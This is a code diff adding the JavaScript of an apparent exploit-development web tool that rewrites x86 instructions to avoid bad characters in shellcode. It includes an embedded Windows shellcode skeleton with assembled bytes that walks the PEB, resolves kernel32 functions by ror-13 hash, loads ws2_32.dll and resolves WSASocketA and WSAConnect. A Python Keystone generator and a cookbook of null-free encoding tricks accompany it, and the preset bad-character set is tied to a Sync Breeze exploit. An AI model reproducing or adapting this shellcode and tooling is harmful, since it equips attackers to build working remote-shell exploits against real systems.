+    html += emptyMsg("No single-register rewrite found. Try another register — the mov opcode itself (0x" +
+      hx2(0xb8+r) + ") may be the blocked byte — or build the value in two halves on the stack.");
+  } else {
+    html += opts.slice(0, 7).map(o => card(o.title, o.seq, o.note, "ok")).join("");
+  }
+  // register advice
+  const blocked = REGS.map((_,i)=>i).filter(i => bad.has(0xb8+i));
+  if (blocked.length){
+    html += `<p class="lede">Note: <code>mov</code> into ${blocked.map(i=>"<code>"+REGS[i]+"</code>").join(", ")} is itself unusable — opcode ${blocked.map(i=>"<code>0x"+hx2(0xb8+i)+"</code>").join(", ")} is in your set.</p>`;
+  }
+  el.innerHTML = html;
+}
+
+/* ------------------------------------------------------------------ */
+/* DISPLACEMENT                                                        */
+/* ------------------------------------------------------------------ */
+function refreshMem(){
+  const el = document.getElementById("memOut");
+  const dst = rn(document.getElementById("memDst").value);
+  const src = rn(document.getElementById("memSrc").value);
+  const raw = document.getElementById("memDisp").value.trim();
+  const disp = parseInt(raw.replace(/^0x/i,""), 16);
+  if (!Number.isFinite(disp) || disp < 0 || disp > 0x7fffffff){
+    el.innerHTML = emptyMsg("Enter a positive hex displacement, e.g. 0x0c."); return;
+  }
+
+  const naive = [movMem(dst, src, disp)];
+  let html = card("what you wrote", naive, "", okSeq(naive) ? "ok" : "bad");
+  if (okSeq(naive)){
+    el.innerHTML = html + emptyMsg("Nothing to work around — this encodes clean as it stands.");
+    return;
+  }
+  html += `<p class="lede" style="margin-top:18px">Blocked by ${dirtyBytes(naive).map(b=>"<code>0x"+hx2(b)+"</code>").join(", ")}. Build the address in a register first:</p>`;
+
+  const deref = movMem(dst, dst, 0);
+  const results = [];
+
+  // two clean arithmetic steps: +a then -b, a - b = disp
+  for (let a=1; a<=0x7f && results.length<2; a++){
+    const b = a - disp;
+    if (b < 1 || b > 0x7f) continue;
+    const seq = [pushReg(src), popReg(dst), arith("add", dst, a), arith("sub", dst, b), deref];
+    if (okSeq(seq)) results.push({title:"overshoot, then come back", seq,
+      note:`<code>${hxs(a)} - ${hxs(b)} = ${hxs(disp)}</code>`});
+  }
+  // single clean add
+  {
+    const seq = [pushReg(src), popReg(dst), arith("add", dst, disp), deref];
+    if (okSeq(seq)) results.unshift({title:"add the displacement outright", seq,
+      note:"the immediate is clean once it is its own instruction"});
+  }
+  // add then dec runs
+  for (let n=1; n<=6 && results.length<4; n++){
+    const seq = [pushReg(src), popReg(dst), arith("add", dst, disp+n),
+                 ...Array.from({length:n}, ()=>decReg(dst)), deref];
+    if (okSeq(seq)) results.push({title:`add ${hxs(disp+n)}, then ${n} × dec`, seq,
+      note:"<code>dec</code> is one byte and carries no immediate"});
+  }
+  // scaled-index style: build with shl when disp is a power of two multiple
+  if (!results.length){
+    html += emptyMsg("No rewrite found with this register pair. Try a different destination register, " +
+      "or zero a scratch register and build the offset with inc / shl before adding the base.");
+  } else {
+    html += results.slice(0,4).map(o => card(o.title, o.seq, o.note, "ok")).join("");
+  }
+  if (dst === src){
+    html += `<p class="lede">Destination and base are the same register, so the <code>push</code>/<code>pop</code> pair is redundant — but it keeps the base intact when they differ, which is usually what you want inside a loop.</p>`;
+  }
+  el.innerHTML = html;
+}
+
+/* ------------------------------------------------------------------ */
+/* ROTATE                                                              */
+/* ------------------------------------------------------------------ */
+function refreshRot(){
+  const el  = document.getElementById("rotOut");
+  const op  = document.getElementById("rotOp").value;
+  const r   = rn(document.getElementById("rotReg").value);
+  const raw = document.getElementById("rotN").value.trim();
+  const n   = parseInt(raw.replace(/^0x/i,""), 16);
+  if (!Number.isFinite(n) || n < 1 || n > 31){
+    el.innerHTML = emptyMsg("Enter a count between 0x01 and 0x1f."); return;
+  }
+
+  const naive = [shiftImm(op, r, n)];
+  let html = card("what you wrote", naive, "", okSeq(naive) ? "ok" : "bad");
+  if (okSeq(naive)){
+    el.innerHTML = html + emptyMsg("Nothing to work around — this encodes clean as it stands.");
+    return;
+  }
+  html += `<p class="lede" style="margin-top:18px">Blocked by ${dirtyBytes(naive).map(b=>"<code>0x"+hx2(b)+"</code>").join(", ")}.</p>`;
+
+  const results = [];
+  const rotary = (op === "ror" || op === "rol");
+
+  // split into two of the same op, counts summing to n
+  for (let a=1; a<n && results.length<3; a++){
+    const seq = [shiftImm(op, r, a), shiftImm(op, r, n-a)];
+    if (okSeq(seq)) results.push({title:`split into ${hxs(a)} + ${hxs(n-a)}`, seq,
+      note:`two ${op} operations compose to ${op} by ${hxs(n)}`});
+  }
+  // rotate past and come back the other way
+  if (rotary){
+    const inv = op === "ror" ? "rol" : "ror";
+    for (let k=1; k<=31 && results.length<5; k++){
+      if (n + k > 31) break;
+      const seq = [shiftImm(op, r, n+k), shiftImm(inv, r, k)];
+      if (okSeq(seq)) results.push({title:`${op} ${hxs(n+k)}, then ${inv} ${hxs(k)}`, seq,
+        note: k === 1 ? "<code>"+inv+" reg, 1</code> uses the D1 form — no immediate byte at all" : ""});
+    }
+  }
+
+  if (!results.length){
+    html += emptyMsg("No two-instruction split found. For a rotate you can always fall back to repeating " +
+      "the single-bit form (D1) " + n + " times — long, but it carries no immediate byte.");
+    const seq = Array.from({length:n}, ()=>shiftImm(op, r, 1));
+    if (okSeq(seq)) html += card("single-bit form, repeated", seq, "", "ok");
+  } else {
+    html += results.slice(0,4).map(o => card(o.title, o.seq, o.note, "ok")).join("");
+  }
+  if (!rotary){
+    html += `<p class="lede">Shifts discard bits rather than wrapping, so only the split applies — there is no way back once a bit is gone.</p>`;
+  }
+  el.innerHTML = html;
+}
+
+/* ------------------------------------------------------------------ */
+/* SHORT JUMP                                                          */
+/* ------------------------------------------------------------------ */
+function refreshJmp(){
+  const el  = document.getElementById("jmpOut");
+  const opc = parseInt(document.getElementById("jmpOp").value, 16);
+  const raw = document.getElementById("jmpD").value.trim();
+  let d = parseInt(raw.replace(/^0x/i,""), 16);
+  if (!Number.isFinite(d)){ el.innerHTML = emptyMsg("Enter the displacement byte, e.g. 0x09."); return; }
+  d &= 255;
+
+  const name = document.getElementById("jmpOp").selectedOptions[0].textContent;
+  const naive = [ins(`${name.split(" ")[0]} short  (+${hxs(d)})`, [opc, d])];
+  let html = card("what you wrote", naive, "", okSeq(naive) ? "ok" : "bad");
+
+  if (okByte(opc) && okByte(d)){
+    el.innerHTML = html + emptyMsg("Nothing to work around — this encodes clean as it stands.");
+    return;
+  }
+  if (!okByte(opc)){
+    html += `<p class="lede" style="margin-top:18px">The opcode itself (<code>0x${hx2(opc)}</code>) is in your set. Invert the condition and jump over a 2-byte <code>jmp short</code> instead, or restructure so the branch falls through.</p>`;
+  }
+  if (!okByte(d)){
+    const pads = [];
+    for (let p=1; p<=24; p++){
+      const nd = (d + p) & 255;
+      if (nd > 0x7f) break;
+      if (okByte(nd)) pads.push({p, nd});
+      if (pads.length >= 5) break;
+    }
+    html += `<p class="lede" style="margin-top:18px">Distance <code>0x${hx2(d)}</code> is blocked. Pad the skipped block so the distance changes:</p>`;
+    if (!pads.length){
+      html += emptyMsg("No clean distance within 24 bytes of padding. Restructure the block instead — " +
+        "move the body out of the jump's range, or invert the condition.");
+    } else {
+      html += `<div class="result"><div class="result-head"><span class="result-title">padding options</span>` +
+        `<span class="meta">insert inside the jumped-over block</span></div><div class="scroller"><table class="listing">` +
+        pads.map(x => `<tr><td class="bytes">${hx2(opc)} ${okByte(x.nd)?hx2(x.nd):'<b class="hot">'+hx2(x.nd)+'</b>'}</td>` +
+          `<td class="asm">+ ${x.p} byte${x.p===1?"":"s"} of padding  →  distance 0x${hx2(x.nd)}</td></tr>`).join("") +
+        `</table></div></div>`;
+      html += `<p class="lede">Pad with whatever is harmless in context: <code>nop</code> (0x90), a redundant <code>push</code>/<code>pop</code> pair, or an <code>inc</code>/<code>dec</code> of a dead register. The padding goes <em>inside</em> the block the jump skips, not before the jump.</p>`;
+    }
+  }
+  el.innerHTML = html;
+}
+
+/* ------------------------------------------------------------------ */
+/* SCAN                                                                */
+/* ------------------------------------------------------------------ */
+function refreshScan(){
+  const el = document.getElementById("scanOut");
+  const bytes = parseBytes(document.getElementById("scanIn").value);
+  if (!bytes.length){ el.innerHTML = emptyMsg("Paste some bytes to scan."); return; }
+
+  const hits = [];
+  bytes.forEach((b,i) => { if (bad.has(b)) hits.push({i, b}); });
+
+  let head = `<div class="result"><div class="result-head">
+      <span class="result-title">${bytes.length} byte${bytes.length===1?"":"s"}</span>
+      <span class="meta"><span class="tag${hits.length?" bad":""}">${hits.length ? hits.length+" blocked" : "clean"}</span></span>
+    </div>`;
+  if (hits.length){
+    head += `<div class="scroller"><table class="listing">` +
+      hits.map(h => `<tr><td class="bytes"><b class="hot">${hx2(h.b)}</b></td>` +
+        `<td class="asm">offset ${h.i}  (0x${h.i.toString(16).padStart(4,"0")})</td></tr>`).join("") +
+      `</table></div>`;
+  }
+  head += `</div>`;
+
+  let dump = "";
+  for (let off=0; off<bytes.length; off+=16){
+    const row = bytes.slice(off, off+16);
+    const hex = row.map(b => bad.has(b)
+      ? `<span class="hit">${hx2(b)}</span>` : hx2(b)).join(" ");
+    const asc = row.map(b => {
+      const ch = (b >= 0x20 && b < 0x7f) ? String.fromCharCode(b) : ".";
+      const safe = esc(ch);
+      return bad.has(b) ? `<span class="hit">${safe}</span>` : safe;
+    }).join("");
+    dump += `<span class="off">${off.toString(16).padStart(8,"0")}</span>  ${hex.padEnd(0)}` +
+            `${"   ".repeat(16-row.length)}  ${asc}\n`;
+  }
+  el.innerHTML = head + `<pre class="dump">${dump}</pre>`;
+}
+
+/* ------------------------------------------------------------------ */
+/* SKELETON — encodings produced by keystone, checked here, not guessed */
+/* ------------------------------------------------------------------ */
+const SKEL = [["l"," start:"],["c","   int3                            ;","Breakpoint for WinDbg. REMOVE ME WHEN NOT DEBUGGING"],["i","   mov   ebp, esp                  ;","","89e5"],["i","   add   esp, 0xfffffdf0           ;","Avoid NULL bytes","81c4f0fdffff"],["b"],["l"," find_kernel32:"],["i","   xor   ecx, ecx                  ;","ECX = 0","31c9"],["i","   mov   esi, fs:[ecx+0x30]        ;","ESI = &(PEB) ([FS:0x30])","648b7130"],["i","   mov   esi, [esi+0x0c]           ;","ESI = PEB->Ldr","8b760c"],["i","   mov   esi, [esi+0x1c]           ;","ESI = PEB->Ldr.InInitOrder","8b761c"],["b"],["l"," next_module:"],["i","   mov   ebx, [esi+0x08]           ;","EBX = InInitOrder[X].base_address","8b5e08"],["i","   mov   edi, [esi+0x20]           ;","EDI = InInitOrder[X].module_name","8b7e20"],["i","   mov   esi, [esi]                ;","ESI = InInitOrder[X].flink (next)","8b36"],["i","   cmp   [edi+12*2], cx            ;","(unicode) modulename[12] == 0x00 ?","66394f18"],["i","   jne   next_module               ;","no: try the next module","75f2"],["b"],["l"," find_function_shorten:"],["i","   jmp   find_function_shorten_bnc ;","short jump","eb06"],["b"],["l"," find_function_ret:"],["i","   pop   esi                       ;","pop the return address off the stack","5e"],["i","   mov   [ebp+0x04], esi           ;","save find_function for later","897504"],["i","   jmp   resolve_symbols_kernel32  ;","","eb54"],["b"],["l"," find_function_shorten_bnc:"],["i","   call  find_function_ret         ;","relative call with a negative offset","e8f5ffffff"],["b"],["l"," find_function:"],["i","   pushad                          ;","save all registers; kernel32 base is in EBX","60"],["i","   mov   eax, [ebx+0x3c]           ;","offset to the PE signature","8b433c"],["i","   mov   edi, [ebx+eax+0x78]       ;","Export Table Directory RVA","8b7c0378"],["i","   add   edi, ebx                  ;","Export Table Directory VMA","01df"],["i","   mov   ecx, [edi+0x18]           ;","NumberOfNames","8b4f18"],["i","   mov   eax, [edi+0x20]           ;","AddressOfNames RVA","8b4720"],["i","   add   eax, ebx                  ;","AddressOfNames VMA","01d8"],["i","   mov   [ebp-4], eax              ;","save AddressOfNames VMA","8945fc"],["b"],["l"," find_function_loop:"],["i","   jecxz find_function_finished    ;","jump to the end if ECX is 0","e336"],["i","   dec   ecx                       ;","decrement the name counter","49"],["i","   mov   eax, [ebp-4]              ;","restore AddressOfNames VMA","8b45fc"],["i","   mov   esi, [eax+ecx*4]          ;","RVA of the symbol name","8b3488"],["i","   add   esi, ebx                  ;","VMA of the symbol name","01de"],["b"],["l"," compute_hash:"],["i","   xor   eax, eax                  ;","null EAX","31c0"],["i","   cdq                             ;","null EDX","99"],["i","   cld                             ;","clear direction","fc"],["b"],["l"," compute_hash_again:"],["i","   lodsb                           ;","load the next byte from ESI into AL","ac"],["i","   test  al, al                    ;","check for the null terminator","84c0"],["i","   jz    compute_hash_finished     ;","ZF set: end of the name","7407"],["i","   ror   edx, 0x0d                 ;","rotate EDX 13 bits right","c1ca0d"],["i","   add   edx, eax                  ;","add the byte to the accumulator","01c2"],["i","   jmp   compute_hash_again        ;","next iteration","ebf4"],["b"],["l"," compute_hash_finished:"],["l"," find_function_compare:"],["i","   cmp   edx, [esp+0x24]           ;","computed hash vs requested hash","3b542424"],["i","   jnz   find_function_loop        ;","no match: next name","75df"],["i","   mov   edx, [edi+0x24]           ;","AddressOfNameOrdinals RVA","8b5724"],["i","   add   edx, ebx                  ;","AddressOfNameOrdinals VMA","01da"],["i","   mov   cx, [edx+2*ecx]           ;","the function's ordinal","668b0c4a"],["i","   mov   edx, [edi+0x1c]           ;","AddressOfFunctions RVA","8b571c"],["i","   add   edx, ebx                  ;","AddressOfFunctions VMA","01da"],["i","   mov   eax, [edx+4*ecx]          ;","the function RVA","8b048a"],["i","   add   eax, ebx                  ;","the function VMA","01d8"],["i","   mov   [esp+0x1c], eax           ;","overwrite the pushad copy of EAX","8944241c"],["b"],["l"," find_function_finished:"],["i","   popad                           ;","restore registers","61"],["i","   ret                             ;","","c3"],["b"],["l"," resolve_symbols_kernel32:"],["i","   push  0x78b5b983                ;","TerminateProcess hash","6883b9b578"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x10], eax           ;","save TerminateProcess","894510"],["b"],["i","   push  0xec0e4e8e                ;","LoadLibraryA hash","688e4e0eec"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x14], eax           ;","save LoadLibraryA","894514"],["b"],["i","   push  0x16b3fe72                ;","CreateProcessA hash","6872feb316"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x18], eax           ;","save CreateProcessA","894518"],["b"],["l"," load_ws2_32:"],["i","   xor   eax, eax                  ;","null EAX","31c0"],["i","   mov   ax, 0x6c6c                ;","end of the string into AX","66b86c6c"],["i","   push  eax                       ;","pushes the null terminator with it","50"],["i","   push  0x642e3233                ;","\"32.d\"","6833322e64"],["i","   push  0x5f327377                ;","\"ws2_\"  ->  \"ws2_32.dll\"","687773325f"],["i","   push  esp                       ;","pointer to the string","54"],["i","   call  dword ptr [ebp+0x14]      ;","call LoadLibraryA","ff5514"],["b"],["l"," resolve_symbols_ws2_32:"],["i","   mov   ebx, eax                  ;","ws2_32.dll base into EBX","89c3"],["b"],["i","   push  0x3bfcedcb                ;","WSAStartup hash","68cbedfc3b"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x1c], eax           ;","save WSAStartup","89451c"],["b"],["i","   push  0xadf509d9                ;","WSASocketA hash","68d909f5ad"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x20], eax           ;","save WSASocketA","894520"],["b"],["i","   push  0xb32dba0c                ;","WSAConnect hash","680cba2db3"],["i","   call  dword ptr [ebp+0x04]      ;","call find_function","ff5504"],["i","   mov   [ebp+0x24], eax           ;","save WSAConnect","894524"],["b"],["l"," exec_shellcode:"],["i","   xor   ecx, ecx                  ;","null ECX","31c9"],["i","   push  ecx                       ;","uExitCode","51"],["i","   push  0xffffffff                ;","hProcess","6aff"],["i","   call  dword ptr [ebp+0x10]      ;","call TerminateProcess","ff5510"]];
+
+function tabFor(asm){
+  if (/^(ror|rol|shl|shr|sar)\b/.test(asm))      return "Shift / rotate";
+  if (/\[ebp[+-]/.test(asm))                     return "pick another save slot";
+  if (/\[/.test(asm))                            return "Displacement";
+  if (/^(jmp|jne|jnz|jz|je|jecxz|call)\b/.test(asm)) return "Short jump";
+  return "Immediate";
+}
+
+function renderSkel(){
+  const flags = [];
+  let total = 0, body = "";
+
+  for (const row of SKEL){
+    if (row[0] === "b"){ body += "\n"; continue; }
+    if (row[0] === "l"){ body += '    "' + esc(row[1].padEnd(36)) + '"  #\n'; continue; }
+    if (row[0] === "c"){ body += '    #"' + esc(row[1]) + '"  #   ' + esc(row[2]) + "\n"; continue; }
+
+    const bytes = [];
+    for (let i=0; i<row[3].length; i+=2) bytes.push(parseInt(row[3].substr(i,2), 16));
+    total += bytes.length;
+    const dirty = [...new Set(bytes.filter(b => bad.has(b)))];
+    const line = ('    "' + row[1] + '"  #   ' + (row[2] || "")).replace(/\s+$/, "");
+
+    if (dirty.length){
+      const asm = row[1].trim().replace(/\s*;$/, "");
+      flags.push({asm, dirty, hex: bytes.map(hx2).join(" ")});
+      body += '<span class="warnline">' + esc(line) +
+              "      <<<  " + dirty.map(b => "0x"+hx2(b)).join(" ") + "</span>\n";
+    } else {
+      body += esc(line) + "\n";
+    }
+  }
+
+  const badLit = [...bad].sort((a,b)=>a-b).map(b => "\\x"+hx2(b)).join("");
+  const head =
+`#!/usr/bin/env python3
+# PEB walk -> find_function (ror-13 hash) -> resolve symbols from kernel32,
+# then LoadLibraryA("ws2_32.dll") and resolve the winsock calls.
+import sys
+from keystone import *
+
+BADCHARS = b"${badLit}"
+
+CODE = (
+`;
+  const tail =
+`)
+
+def main():
+    ks = Ks(KS_ARCH_X86, KS_MODE_32)
+    enc, count = ks.asm(CODE)
+    sh = bytes(enc)
+    print("[+] %d instructions, %d bytes" % (count, len(sh)))
+
+    hits = [(i, b) for i, b in enumerate(sh) if b in BADCHARS]
+    if hits:
+        print("[-] %d bad chars" % len(hits))
+        for i, b in hits:
+            print("    offset %4d: \\\\x%02x" % (i, b))
+        attribute(ks)
+        sys.exit(1)
+
+    print("[+] no bad chars")
+    print('"' + "".join("\\\\x%02x" % b for b in sh) + '"')
+
+
+def attribute(ks):
+    """Assemble line by line so each bad byte names its source line.
+
+    Labels and relative jumps will not assemble in isolation and are skipped,
+    so trust the line this prints, not any offset derived from it."""
+    print("[*] lines that produce a bad byte:")
+    for line in [l.strip() for l in CODE.split(";") if l.strip()]:
+        try:
+            b = bytes(ks.asm(line)[0])
+        except KsError:
+            continue
+        hit = sorted({c for c in b if c in BADCHARS})
+        if hit:
+            print("    %-34s %-20s %s" % (
+                line, b.hex(" "), " ".join("\\\\x%02x" % c for c in hit)))
+
+
+if __name__ == "__main__":
+    main()
+`;
+
+  document.getElementById("skelPy").innerHTML = esc(head) + body + esc(tail);
+  document.getElementById("skelMeta").innerHTML =
+    `<span class="tag${flags.length ? " bad" : ""}">${flags.length ? flags.length + " lines blocked" : "clean"}</span>` +
+    ` &nbsp;${total} bytes assembled`;
+
+  const sum = document.getElementById("skelSummary");
+  if (!flags.length){
+    sum.innerHTML = emptyMsg("Every line in the scaffold encodes clean under this set. Nothing to rewrite.");
+    return;
+  }
+  sum.innerHTML = `<div class="result">
+    <div class="result-head"><span class="result-title">lines to rewrite</span>
+      <span class="meta">${flags.length} of them</span></div>
+    <div class="scroller"><table class="listing">` +
+    flags.map(f => `<tr>
+        <td class="bytes">${f.hex.split(" ").map(h =>
+            bad.has(parseInt(h,16)) ? '<b class="hot">'+h+'</b>' : h).join(" ")}</td>
+        <td class="asm">${esc(f.asm)}</td>
+        <td class="note">${esc(tabFor(f.asm))}</td>
+      </tr>`).join("") +
+    `</table></div></div>`;
+}
+
+/* ------------------------------------------------------------------ */
+/* COOKBOOK                                                            */
+/* ------------------------------------------------------------------ */
+const RECIPES = [
+  { h:"Zero a register",
+    p:"A literal zero immediate is four null bytes. Never write one.",
+    code:`<span class="x">mov eax, 0</span>              <span class="c">; b8 00 00 00 00</span>
+xor eax, eax             <span class="c">; 31 c0</span>
+sub eax, eax             <span class="c">; 29 c0  (same cost, different bytes)</span>` },
+
+  { h:"Push a short string",
+    p:"Strings shorter than a multiple of four need a terminator, and that terminator is a null. Build it in a register instead.",
+    code:`xor eax, eax             <span class="c">; terminator</span>
+mov ax, 0x6c6c           <span class="c">; "ll" + two zero bytes above it</span>
+push eax
+push 0x642e3233          <span class="c">; "32.d"</span>
+push 0x5f327377          <span class="c">; "ws2_"   -&gt; "ws2_32.dll"</span>
+push esp                 <span class="c">; pointer to it</span>` },
+
+  { h:"A string fragment that contains a null",
+    p:"Negate it. The complement of a value with high nulls usually has none.",
+    code:`<span class="x">push 0x00657865</span>         <span class="c">; "exe\\0"</span>
+mov eax, 0xff9a879b      <span class="c">; the negation</span>
+neg eax                  <span class="c">; back to 0x00657865</span>
+push eax` },
+
+  { h:"PEB walk offsets",
+    p:"0x0c and 0x1c and 0x20 are the offsets you need and the bytes you usually can't send.",
+    code:`<span class="x">mov esi, [esi+0x0c]</span>     <span class="c">; 8b 76 0c</span>
+push esi
+pop  edi
+add  edi, 0x0e           <span class="c">; 83 c7 0e</span>
+dec  edi
+dec  edi                 <span class="c">; edi = esi + 0x0c</span>
+mov  edi, [edi]` },
+
+  { h:"ror 13 in the hash loop",
+    p:"Two rotations compose, so rotate too far and come back. The single-bit form carries no immediate at all.",
+    code:`<span class="x">ror edx, 0x0d</span>           <span class="c">; c1 ca 0d</span>
+ror edx, 0x0e            <span class="c">; c1 ca 0e</span>
+rol edx, 1               <span class="c">; d1 c2   — D1 form, no imm byte</span>` },
+
+  { h:"A hash with a bad byte in it",
+    p:"The hash is just a number. Assemble a neighbour and correct it.",
+    code:`<span class="x">push 0xadf509d9</span>         <span class="c">; 09 is blocked</span>
+mov eax, 0xadf508d9
+xor ecx, ecx
+mov ch, 0x01             <span class="c">; ecx = 0x100</span>
+add eax, ecx             <span class="c">; eax = 0xadf509d9</span>
+push eax` },
+
+  { h:"Correcting only the low byte",
+    p:"If the low byte is large enough that subtracting won't borrow, the upper three are untouched and a one-byte add puts it back.",
+    code:`mov eax, 0xb32dba08      <span class="c">; target minus 4</span>
+add al, 0x04             <span class="c">; 04 04  — no carry, so only al changes</span>` },
+
+  { h:"A jump whose distance is blocked",
+    p:"The distance isn't yours to choose directly — change it by padding the block the jump skips over.",
+    code:`<span class="x">jz short done</span>           <span class="c">; 74 09</span>
+<span class="c">; add 5 bytes of padding inside the skipped block:</span>
+jz short done            <span class="c">; 74 0e</span>
+    ...
+    nop                  <span class="c">; ×5</span>
+done:` },
+
+  { h:"Scaled index addressing",
+    p:"A SIB byte often lands on a blocked value. Do the multiply yourself.",
+    code:`<span class="x">mov cx, [edx+2*ecx]</span>     <span class="c">; 66 8b 0c 4a</span>
+shl ecx, 1
+add edx, ecx
+push edx
+pop  esi
+mov  cx, [esi]` },
+
+  { h:"Moving the stack pointer",
+    p:"A small negative adjustment encodes with three 0xff bytes; a large positive one often doesn't.",
+    code:`<span class="x">sub esp, 0x210</span>          <span class="c">; 81 ec 10 02 00 00</span>
+add esp, 0xfffffdf0      <span class="c">; same result, no nulls</span>` }
+];
+
+function renderBook(){
+  document.getElementById("bookOut").innerHTML = RECIPES.map(r =>
+    `<div class="recipe"><h3>${esc(r.h)}</h3><p>${esc(r.p)}</p><pre>${r.code}</pre></div>`).join("");
+}
+
+/* ------------------------------------------------------------------ */
+/* wiring                                                              */
+/* ------------------------------------------------------------------ */
+function refresh(){
+  refreshImm(); refreshMem(); refreshRot(); refreshJmp(); refreshScan(); renderSkel();
+}
+
+document.addEventListener("click", e => {
+  const btn = e.target.closest(".copybtn");
+  if (!btn) return;
+  const pre = btn.closest(".result").querySelector("pre.py");
+  const flash = msg => { btn.textContent = msg; setTimeout(() => btn.textContent = "Copy as Python", 1600); };
+  const select = () => {
+    const range = document.createRange();
+    range.selectNodeContents(pre);
+    const sel = getSelection();
+    sel.removeAllRanges();
+    sel.addRange(range);
+    flash("Selected — press Ctrl+C");
+  };
+  try {
+    navigator.clipboard.writeText(pre.textContent).then(() => flash("Copied"), select);
+  } catch (_) { select(); }
+});
+
+document.querySelectorAll("nav.tabs button").forEach(b => {
+  b.addEventListener("click", () => {
+    document.querySelectorAll("nav.tabs button").forEach(x => x.setAttribute("aria-selected", String(x === b)));
+    ["imm","mem","rot","jmp","scan","skel","book"].forEach(t => {
+      document.getElementById("tab-"+t).hidden = (t !== b.dataset.tab);
+    });
+  });
+});
+
+document.getElementById("applyBad").addEventListener("click", () => {
+  setBad(parseBytes(document.getElementById("badInput").value));
+});
+document.getElementById("badInput").addEventListener("keydown", e => {
+  if (e.key === "Enter") setBad(parseBytes(e.target.value));
+});
+document.querySelectorAll("button.preset").forEach(b => {
+  b.addEventListener("click", () => {
+    document.getElementById("badInput").value = b.dataset.set
+      ? parseBytes(b.dataset.set).map(x => "\\x"+hx2(x)).join("") : "";
+    setBad(parseBytes(b.dataset.set));
+  });
+});
+
+["immVal","immReg","immMode"].forEach(id =>
+  document.getElementById(id).addEventListener("input", refreshImm));
+["memDst","memSrc","memDisp"].forEach(id =>
+  document.getElementById(id).addEventListener("input", refreshMem));
+["rotOp","rotReg","rotN"].forEach(id =>
+  document.getElementById(id).addEventListener("input", refreshRot));
+["jmpOp","jmpD"].forEach(id =>
+  document.getElementById(id).addEventListener("input", refreshJmp));
+document.getElementById("scanIn").addEventListener("input", refreshScan);
+
+// open on a real case: the set from a Sync Breeze payload, and a hash that trips it
+setBad(parseBytes("00 09 0a 0b 0c 0d 20"));
+document.getElementById("badInput").value = badString();
+renderBook();
+</script>
